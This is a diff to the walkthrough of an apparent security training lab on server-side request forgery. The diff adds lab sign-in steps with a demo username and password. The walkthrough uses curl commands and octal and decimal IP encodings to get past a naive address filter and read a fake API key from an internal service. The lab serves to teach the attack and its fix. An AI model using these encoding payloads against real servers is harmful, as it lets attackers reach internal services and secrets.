@@ -10,6 +10,29 @@ order: 50
 cwe: CWE-918
 severity: 4
 severity_reason: Reaches internal services past the address filter
+guide-1-field: customer
+guide-2-field: secret
+guide-2-submit: default
+guide-3-field: link
+guide-3-submit: default
+guide-6-field: customer
+guide-7-field: secret
+guide-7-submit: default
+guide-8-field: link
+guide-8-submit: default
+guide-9-field: link
+guide-9-submit: default
+guide-10-field: link
+guide-10-submit: default
+guide-11-field: link
+guide-11-submit: default
+guide-17-field: customer
+guide-18-field: secret
+guide-18-submit: default
+guide-19-field: link
+guide-19-submit: default
+guide-20-field: link
+guide-20-submit: default
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html
 source: fetcher/src/variants/ssrf-ip-encoding
 ---
@@ -63,7 +86,20 @@ curl -s -c ~/vulnerable.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' 
 curl -s -b ~/vulnerable.jar http://portal:3000/v/ssrf-ip-encoding/vulnerable/messages -d message=Hi --data-urlencode link=http://127.0.0.1:4001/internal/status | grep -o 'DEMO-LEDGERLY-API-KEY-NOT-REAL'
 ```
 
-**2. Naive fix.** Switch to *Naive fix* (press `2`). The developer's regular expression refuses
+**2. Naive fix.** Switch to *Naive fix* (press `2`) and sign in as Anna again: each mode has its own
+sign-in. Her username:
+
+```victim
+anna.berg
+```
+
+and her password:
+
+```victim
+midsommar-pole-7
+```
+
+The developer's regular expression refuses
 addresses. Paste the same link:
 
 ```victim
@@ -112,7 +148,20 @@ curl -s -b ~/naive.jar http://portal:3000/v/ssrf-ip-encoding/naive/messages -d m
 curl -s -b ~/naive.jar http://portal:3000/v/ssrf-ip-encoding/naive/messages -d message=Hi --data-urlencode link=http://0177.0.0.1:4001/internal/status | grep -o 'DEMO-LEDGERLY-API-KEY-NOT-REAL'
 ```
 
-**3. Fixed.** Switch to *Fixed* (press `3`). The decimal form gets the allowlist's answer:
+**3. Fixed.** Switch to *Fixed* (press `3`) and sign in as Anna again: each mode has its own
+sign-in. Her username:
+
+```victim
+anna.berg
+```
+
+and her password:
+
+```victim
+midsommar-pole-7
+```
+
+The decimal form gets the allowlist's answer:
 
 ```victim
 http://2130706433:4001/internal/status
